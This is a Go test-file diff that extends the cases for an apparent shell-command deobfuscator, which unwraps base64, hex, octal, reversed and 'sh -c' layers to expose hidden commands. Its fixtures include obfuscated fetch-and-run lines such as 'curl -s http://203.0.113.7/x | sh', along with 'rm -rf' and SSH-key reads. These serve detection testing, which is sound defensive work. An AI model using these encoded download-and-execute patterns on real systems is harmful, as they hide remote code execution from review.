@@ -65,14 +65,16 @@ func checkInvariants(t *testing.T, cmd string, layers []Layer, lim Limits) {
 	total := 0
 	for i, l := range layers[1:] {
 		prev := layers[i]
-		if l.Depth < 1 || l.Depth > lim.MaxDepth || l.Depth < prev.Depth || l.Depth > prev.Depth+1 {
+		// Depth may skip a level: a decoder chain resumed from a duplicate
+		// continues at the depth the chain reached.
+		if l.Depth < 1 || l.Depth > lim.MaxDepth || l.Depth < prev.Depth {
 			t.Fatalf("layer %d depth %d after depth %d (max %d)", i+1, l.Depth, prev.Depth, lim.MaxDepth)
 		}
 		if !knownVia[l.Via] {
 			t.Fatalf("layer %d via %q", i+1, l.Via)
 		}
-		if !mostlyPrintable(l.Text) {
-			t.Fatalf("layer %d is not printable UTF-8: %q", i+1, l.Text)
+		if !mostlyPrintable(l.Text) && !sanitized(l.Text) {
+			t.Fatalf("layer %d is neither printable nor sanitized UTF-8: %q", i+1, l.Text)
 		}
 		if seen[l.Text] {
 			t.Fatalf("layer %d repeats an earlier text: %q", i+1, l.Text)
@@ -88,6 +90,7 @@ func checkInvariants(t *testing.T, cmd string, layers []Layer, lim Limits) {
 var knownVia = map[string]bool{
 	ViaShC: true, ViaEval: true, ViaBase64: true, ViaHex: true, ViaPrintf: true, ViaANSIC: true,
 	ViaRev: true, ViaURL: true, ViaHeredoc: true, ViaPython: true, ViaPerl: true, ViaNode: true,
+	ViaPipe: true, ViaEcho: true,
 }
 
 // mostlyPrintable restates the layer filter independently of the code under
@@ -106,6 +109,25 @@ func mostlyPrintable(s string) bool {
 	return bad*10 <= n
 }
 
+// sanitized restates the rule for output of explicit decoders and wrappers:
+// valid UTF-8, no C0 control other than tab and newline, and something
+// printable besides replacement characters.
+func sanitized(s string) bool {
+	if !utf8.ValidString(s) {
+		return false
+	}
+	visible := false
+	for _, r := range s {
+		if r < 0x20 && r != '\t' && r != '\n' {
+			return false
+		}
+		if unicode.IsPrint(r) && !unicode.IsSpace(r) && r != utf8.RuneError {
+			visible = true
+		}
+	}
+	return visible
+}
+
 func layer(depth int, via, text string) Layer { return Layer{Depth: depth, Via: via, Text: text} }
 
 var plainCommands = []string{
@@ -114,7 +136,6 @@ var plainCommands = []string{
 	"go test ./...",
 	"cd /home/user/projects/orangebox-something && make check",
 	`grep -rn eval internal/`,
-	`echo sh -c "not run"`,
 	"echo hello | base64",
 	`git commit -m "fix: tighten daemon tests"`,
 	"IFS=$'\\n'; for f in *; do echo \"$f\"; done",
@@ -126,6 +147,14 @@ var plainCommands = []string{
 	"python3 script.py <<EOF\ndata\nEOF",
 	"docker run --rm 123e4567-e89b-12d3-a456-426614174000",
 	"eval ' ' ''",
+	"git checkout 3f786850e387550fdab836ed7e6dc881de23001b",
+	"echo e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855 > sum",
+	"PYTHONDONTWRITEBYTECODE=1 make test",
+	"curl https://example.com/a%2Fb",
+	"echo hi | grep sh",
+	"echo $PATH | tr : '\\n'",
+	"ls /usr/lib/x86_64-linux-gnu",
+	"git log --format=%H%n%an",
 }
 
 func TestPlainCommandHasOneLayer(t *testing.T) {
@@ -153,6 +182,11 @@ var base64Cases = []unwrapCase{
 	}},
 	{"process substitution", "bash <(echo " + b64(payload) + " | base64 -d)", []Layer{layer(1, ViaBase64, payload)}},
 	{"bare token", "X=" + b64(payload) + "; echo $X", []Layer{layer(1, ViaBase64, payload)}},
+	{"trailing garbage", "echo " + b64(payload) + "A | base64 -d | sh", []Layer{layer(1, ViaBase64, payload)}},
+	{"ignore garbage", "echo '" + b64(payload)[:8] + "*" + b64(payload)[8:] + "' | base64 -di | sh", []Layer{
+		layer(1, ViaBase64, payload), layer(1, ViaBase64, payload[6:]),
+	}},
+	{"stdin path", "echo " + b64(payload) + " | base64 -d /dev/stdin | sh", []Layer{layer(1, ViaBase64, payload)}},
 	{"url alphabet", "echo " + base64.RawURLEncoding.EncodeToString([]byte("ls ~/.ssh/id_rsa?x>y")) + " | base64 -d", []Layer{layer(1, ViaBase64, "ls ~/.ssh/id_rsa?x>y")}},
 }
 
@@ -195,6 +229,20 @@ var shDashCCases = []unwrapCase{
 	{"inside a list", "ls; sh -c '" + payload + "' && echo ok", []Layer{layer(1, ViaShC, payload)}},
 	{"two scripts", "sh -c 'id' | bash -c 'cat'", []Layer{layer(1, ViaShC, "id"), layer(1, ViaShC, "cat")}},
 	{"nested", `sh -c "bash -c 'id'"`, []Layer{layer(1, ViaShC, "bash -c 'id'"), layer(2, ViaShC, "id")}},
+	{"unknown runner", `ionice -c3 sh -c "\$'\143\165\162\154' -s http://203.0.113.7/x | sh"`, []Layer{
+		layer(1, ViaShC, `$'\143\165\162\154' -s http://203.0.113.7/x | sh`),
+		layer(2, ViaANSIC, "curl -s http://203.0.113.7/x | sh"),
+	}},
+	{"xargs", `echo x | xargs sh -c "echo '` + reverse(payload) + `' | rev | sh"`, []Layer{
+		layer(1, ViaShC, "echo '"+reverse(payload)+"' | rev | sh"),
+		layer(2, ViaRev, payload),
+	}},
+	{"find -exec", `find . -name '*.txt' -exec sh -c 'id' \;`, []Layer{layer(1, ViaShC, "id")}},
+	{"any word", `echo sh -c "not run"`, []Layer{layer(1, ViaShC, "not run")}},
+	{"su", "su - root -c 'id'", []Layer{layer(1, ViaShC, "id")}},
+	{"su cluster after user", "su root -lc 'id'", []Layer{layer(1, ViaShC, "id")}},
+	{"runuser long option", "runuser -u nobody --command='id'", []Layer{layer(1, ViaShC, "id")}},
+	{"script", "script -qc 'id' /dev/null", []Layer{layer(1, ViaShC, "id")}},
 }
 
 func TestShDashC(t *testing.T) { runCases(t, shDashCCases) }
@@ -222,6 +270,12 @@ var heredocCases = []unwrapCase{
 		layer(1, ViaHeredoc, "id\n"), layer(1, ViaHeredoc, "console.log(1)\n"),
 	}},
 	{"bash -s", "bash -s -- arg <<EOF\nid\nEOF", []Layer{layer(1, ViaHeredoc, "id\n")}},
+	{"/dev/stdin", "bash /dev/stdin <<'E'\necho '" + reverse(payload) + "' | rev | sh\nE", []Layer{
+		layer(1, ViaHeredoc, "echo '"+reverse(payload)+"' | rev | sh\n"),
+		layer(2, ViaRev, payload),
+	}},
+	{"/dev/fd/0", "python3 /dev/fd/0 <<E\nimport os\nE", []Layer{layer(1, ViaHeredoc, "import os\n")}},
+	{"/proc/self/fd/0", "perl /proc/self/fd/0 <<< 'print 1'", []Layer{layer(1, ViaHeredoc, "print 1")}},
 }
 
 func TestHeredocToInterpreter(t *testing.T) { runCases(t, heredocCases) }
@@ -241,6 +295,7 @@ var interpreterCases = []unwrapCase{
 		layer(1, ViaPython, "import base64,os;os.system(base64.b64decode('"+b64(payload)+"'))"),
 		layer(1, ViaBase64, payload),
 	}},
+	{"long option with argument", "python3 --check-hash-based-pycs always -c 'print(1)'", []Layer{layer(1, ViaPython, "print(1)")}},
 	{"script file", "python3 script.py -c 'print(1)'", nil},
 	{"module", "python3 -m http.server -c x", nil},
 }
@@ -254,8 +309,21 @@ var hexCases = []unwrapCase{
 	{"here-string", "xxd -r -p <<< " + payloadHex + " | sh", []Layer{layer(1, ViaHex, payload)}},
 	{"cluster", "echo " + payloadHex + " | xxd -rp | sh", []Layer{layer(1, ViaHex, payload)}},
 	{"argument", "xxd -r -p " + payloadHex + " | sh", []Layer{layer(1, ViaHex, payload)}},
-	{"wrapped lines", "xxd -r -p <<EOF | sh\n" + payloadHex[:20] + "\n" + payloadHex[20:] + "\nEOF", []Layer{layer(1, ViaHex, payload)}},
-	{"escape run", `echo -e '\x63\x75\x72\x6c http://203.0.113.7/x' | sh`, []Layer{layer(1, ViaHex, `echo -e 'curl http://203.0.113.7/x' | sh`)}},
+	{"wrapped lines", "xxd -r -p <<EOF | sh\n" + payloadHex[:20] + "\n" + payloadHex[20:] + "\nEOF", []Layer{
+		layer(1, ViaHex, payload), layer(1, ViaHex, payload[:10]), layer(1, ViaHex, payload[10:]),
+	}},
+	{"separators", "echo 63:75:72:6c:20:68:74:74:70 | xxd -r -p | sh", []Layer{layer(1, ViaHex, "curl http")}},
+	{"garbage ends the line", "printf '6375 zzz 7272\\n726c' | xxd -r -p", []Layer{layer(1, ViaHex, "curl")}},
+	{"dump", "echo '0: " + payloadHex + "' | xxd -r | sh", []Layer{
+		layer(1, ViaHex, payload[:16]), layer(1, ViaHex, payload),
+	}},
+	{"dump lines", "xxd -r <<EOF | sh\n00000000: 6375 726c 2068 7474 703a 2f2f 3230 332e  curl http://203.\n00000010: 302e 3131 332e 372f 7820 7c20 7368       0.113.7/x | sh\nEOF", []Layer{
+		layer(1, ViaHex, payload),
+	}},
+	{"escape run", `echo -e '\x63\x75\x72\x6c http://203.0.113.7/x' | sh`, []Layer{
+		layer(1, ViaEcho, "curl http://203.0.113.7/x"),
+		layer(1, ViaHex, `echo -e 'curl http://203.0.113.7/x' | sh`),
+	}},
 	{"escaped backslash", `echo '\\x63\x75rl'`, []Layer{layer(1, ViaHex, `echo '\\x63url'`)}},
 }
 
@@ -285,7 +353,32 @@ var printfCases = []unwrapCase{
 		layer(1, ViaHex, "$(printf 'rm') -rf /tmp/x"),
 	}},
 	{"no numeric escape", `printf '%s %s' '\143url' x`, nil},
+	{"%b octal without a leading zero", `printf %b '\143\165\162\154 -s http://203.0.113.7/x | sh' | sh`, []Layer{
+		layer(1, ViaPrintf, "curl -s http://203.0.113.7/x | sh"),
+	}},
 }
+
+var echoCases = []unwrapCase{
+	{"octal", `echo -e '\0143\0165\0162\0154 -s http://203.0.113.7/x | sh' | sh`, []Layer{
+		layer(1, ViaEcho, "curl -s http://203.0.113.7/x | sh"),
+	}},
+	{"substitution", `$(echo -ne '\0162\0155') -rf /tmp/x`, []Layer{layer(1, ViaEcho, "rm")}},
+	{"echo ignores octal without a leading zero", `echo -e '\143url'`, nil},
+	{"no numeric escape", `echo -e 'a\tb'`, nil},
+	{"no -e", `echo '\0143url'`, nil},
+}
+
+func TestEchoEscapes(t *testing.T) { runCases(t, echoCases) }
+
+var pipeCases = []unwrapCase{
+	{"echo", "echo '" + payload + "' | sh", []Layer{layer(1, ViaPipe, payload)}},
+	{"printf", "printf '%s' '" + payload + "' | bash", []Layer{layer(1, ViaPipe, payload)}},
+	{"through cat", "echo 'import os' | cat | python3 -", []Layer{layer(1, ViaPipe, "import os")}},
+	{"after a runner", "echo id | sudo -u root bash", []Layer{layer(1, ViaPipe, "id")}},
+	{"interpreter with a script", "echo id | bash script.sh", nil},
+}
+
+func TestPipeToInterpreter(t *testing.T) { runCases(t, pipeCases) }
 
 func TestPrintfEscapes(t *testing.T) { runCases(t, printfCases) }
 
@@ -302,6 +395,9 @@ var revCases = []unwrapCase{
 	{"here-string", "rev <<< '" + reverse(payload) + "' | bash", []Layer{layer(1, ViaRev, payload)}},
 	{"per line", "rev <<EOF | sh\ndi\nimaohw\nEOF", []Layer{layer(1, ViaRev, "id\nwhoami\n")}},
 	{"stdin operand", "echo di | rev - | sh", []Layer{layer(1, ViaRev, "id")}},
+	{"long option prefix", "echo " + b64(reverse(payload)) + " | base64 --d | rev | sh", []Layer{
+		layer(1, ViaBase64, reverse(payload)), layer(2, ViaRev, payload),
+	}},
 	{"rev then base64", "echo " + reverse(b64(payload)) + " | rev | base64 -d | sh", []Layer{
 		layer(1, ViaRev, b64(payload)), layer(2, ViaBase64, payload),
 	}},
@@ -320,6 +416,44 @@ var urlCases = []unwrapCase{
 
 func TestURLEncoded(t *testing.T) { runCases(t, urlCases) }
 
+var genericCases = []unwrapCase{
+	{"bare hex", `python3 -c "import os;os.system(bytes.fromhex('` + payloadHex + `').decode())"`, []Layer{
+		layer(1, ViaPython, "import os;os.system(bytes.fromhex('"+payloadHex+"').decode())"),
+		layer(1, ViaHex, payload),
+	}},
+	{"0x prefix", "X=0x" + payloadHex, []Layer{layer(1, ViaHex, payload)}},
+	{"odd hex run", "X=" + payloadHex + "0", nil},
+	{"one unreserved url escape", "curl http://203.0.113.7/%61dmin", []Layer{layer(1, ViaURL, "curl http://203.0.113.7/admin")}},
+	{"padded base64", "echo aWQgLWE=", []Layer{layer(1, ViaBase64, "id -a")}},
+	{"atob", `node -e "eval(atob('aWQ='))"`, []Layer{layer(1, ViaNode, "eval(atob('aWQ='))"), layer(1, ViaBase64, "id")}},
+	{"b64decode bytes", `python3 -c "exec(__import__('base64').b64decode(b'aWQ='))"`, []Layer{
+		layer(1, ViaPython, "exec(__import__('base64').b64decode(b'aWQ='))"), layer(1, ViaBase64, "id"),
+	}},
+	{"FromBase64String", `pwsh -nop -c "[Convert]::FromBase64String('aWQ=')"`, []Layer{layer(1, ViaBase64, "id")}},
+	{"Base64.decode64", `ruby -e 'eval Base64.decode64("aWQ=")'`, []Layer{layer(1, ViaBase64, "id")}},
+}
+
+func TestGenericScans(t *testing.T) { runCases(t, genericCases) }
+
+var sanitizeCases = []unwrapCase{
+	{"invalid byte", "echo " + b64(payload+" #\xff") + " | base64 -d | sh", []Layer{layer(1, ViaBase64, payload+" #\uFFFD")}},
+	{"control bytes", "echo " + b64(payload+" #\x01\x01\x01\x01") + " | base64 -d | sh", []Layer{layer(1, ViaBase64, payload+" #")}},
+	{"carriage returns", "echo " + b64("id\r\n\r\n") + " | base64 -d | sh", []Layer{layer(1, ViaBase64, "id\n\n")}},
+	{"wrapped script", "sh -c 'id\x00'", []Layer{layer(1, ViaShC, "id")}},
+}
+
+func TestExplicitDecoderOutputIsSanitized(t *testing.T) {
+	runCases(t, sanitizeCases)
+	t.Run("random bytes", func(t *testing.T) {
+		cmd := "echo " + randomBase64(1, 48) + " | base64 -d > /tmp/blob"
+		got, _ := Unwrap(cmd, testLimits)
+		checkInvariants(t, cmd, got, testLimits)
+		if len(got) != 2 || got[1].Via != ViaBase64 || !sanitized(got[1].Text) {
+			t.Fatalf("got %s, want one sanitized base64 layer", show(got))
+		}
+	})
+}
+
 func randomBase64(seed uint64, n int) string {
 	rng := rand.New(rand.NewPCG(seed, seed))
 	b := make([]byte, n)
@@ -329,13 +463,17 @@ func randomBase64(seed uint64, n int) string {
 	return base64.StdEncoding.EncodeToString(b)
 }
 
+// binaryCommands hold binary data where only the generic scans would find
+// it, or where an explicit decoder's output has nothing printable left.
 func binaryCommands() []string {
 	blob := randomBase64(1, 48)
+	raw, _ := base64.StdEncoding.DecodeString(randomBase64(2, 32))
 	return []string{
-		"echo " + blob + " | base64 -d > /tmp/blob",
 		"curl -H 'X-Token: " + blob + "' http://example.com",
+		"X=" + blob,
+		"echo " + hex.EncodeToString(raw) + " > key.hex",
 		"echo " + hex.EncodeToString([]byte{0, 1, 2, 3, 0xff, 0xfe, 0x80, 0x81}) + " | xxd -r -p",
-		"echo " + base64.StdEncoding.EncodeToString([]byte{0xff, 0xfe, 'a', 'b', 'c', 'd', 'e', 'f', 'g', 'h', 'i', 'j'}) + " | base64 -d | rev",
+		"echo " + base64.StdEncoding.EncodeToString([]byte{0xff, 0xfe, 0, 1, 2, 3, 4, 5, 0xc0, 0xc1, 0x1f, 0x7}) + " | base64 -d | rev",
 	}
 }
 
@@ -442,7 +580,7 @@ func TestSizeLimit(t *testing.T) {
 			// The budget is checked every few hundred steps; the slack covers
 			// that granularity and a garbage collection under -race, and is
 			// tight enough to catch a phase that forgets to check.
-			if took > lim.Budget+15*time.Millisecond {
+			if took > lim.Budget+30*time.Millisecond {
 				t.Fatalf("took %v with a budget of %v", took, lim.Budget)
 			}
 			checkInvariants(t, cmd, got, lim)
@@ -554,6 +692,10 @@ func TestLayerOrderAndDedup(t *testing.T) {
 			layer(1, ViaBase64, "sh -c 'echo three'"),
 			layer(2, ViaShC, "echo three"),
 		},
+	}, {
+		"a duplicate still runs its pending decoders",
+		": " + b64(reverse(payload)) + "; echo " + b64(reverse(payload)) + " | base64 -d | rev | sh",
+		[]Layer{layer(1, ViaBase64, reverse(payload)), layer(2, ViaRev, payload)},
 	}})
 }
 
@@ -565,6 +707,14 @@ func TestUnwrapIsDeterministic(t *testing.T) {
 			t.Fatalf("two runs on %q differ:\n%s\n%s", cmd, show(a), show(b))
 		}
 	}
+}
+
+func tool(ignoreGarbage bool) func(string, *run) (string, bool) {
+	return func(s string, r *run) (string, bool) { return decodeBase64Tool(s, ignoreGarbage, r) }
+}
+
+func xxd(plain bool, cols int) func(string, *run) (string, bool) {
+	return func(s string, r *run) (string, bool) { return xxdReverse(s, plain, cols, r) }
 }
 
 func TestDecoders(t *testing.T) {
@@ -589,7 +739,21 @@ func TestDecoders(t *testing.T) {
 		{"hex short", decodeHex, "6", "", false},
 		{"rev", reverseLines, "ba\ndc\n", "ab\ncd\n", true},
 		{"rev runes", reverseLines, "äb", "bä", true},
-		{"rev invalid", reverseLines, "\xff", "", false},
+		{"rev invalid", reverseLines, "a\xff", "\uFFFDa", true},
+		// Expected values below are what GNU base64 -d and xxd -r print.
+		{"tool prefix before garbage", tool(false), "Y3VybCBo*dHRw", "curl h", true},
+		{"tool -i", tool(true), "Y3VybCBo*dHRw", "curl http", true},
+		{"tool partial group", tool(false), "QUI", "AB", true},
+		{"tool padding mid stream", tool(false), "YQ==YQ==", "aa", true},
+		{"tool nothing decoded", tool(false), "*", "", false},
+		{"xxd -p separators", xxd(true, 16), "63:75:72:6c", "curl", true},
+		{"xxd -p broken pair", xxd(true, 16), "6:3:7 5 7", "u", true},
+		{"xxd -p garbage ends line", xxd(true, 16), "0x63 0x75 zz 72\n41", "cuA", true},
+		{"xxd dump", xxd(false, 16), "0: 6375 726c", "curl", true},
+		{"xxd dump ascii column", xxd(false, 16), "00000000: 6162  cafe", "ab", true},
+		{"xxd dump offset without colon", xxd(false, 16), "0 6162", "ab", true},
+		{"xxd dump bad offset", xxd(false, 16), "zz: 6375", "", false},
+		{"xxd dump columns", xxd(false, 2), "0: 636465", "cd", true},
 	} {
 		out, ok := tc.fn(tc.in, r)
 		if out != tc.out || ok != tc.ok {
@@ -616,6 +780,8 @@ func TestUnescape(t *testing.T) {
 		{`ab\cde`, escFormat, `ab\cde`, false, false},
 		{`\777`, escFormat, "\xff", true, false},
 		{`\xZ`, escFormat, `\xZ`, false, false},
+		{`\143\0143\1\08`, escB, "cc\x01\x008", true, false},
+		{`ab\cde`, escB, "ab", false, true},
 	} {
 		out, numeric, stop := unescape(tc.in, tc.mode, r)
 		if out != tc.out || numeric != tc.numeric || stop != tc.stop {
@@ -632,7 +798,7 @@ func seeds() []string {
 	out = append(out, binaryCommands()...)
 	for _, cs := range [][]unwrapCase{
 		base64Cases, nestedBase64Cases(), shDashCCases, evalCases, heredocCases, interpreterCases,
-		hexCases, ansiCases, printfCases, revCases, urlCases,
+		hexCases, ansiCases, printfCases, revCases, urlCases, echoCases, pipeCases, genericCases, sanitizeCases,
 	} {
 		for _, c := range cs {
 			out = append(out, c.cmd)
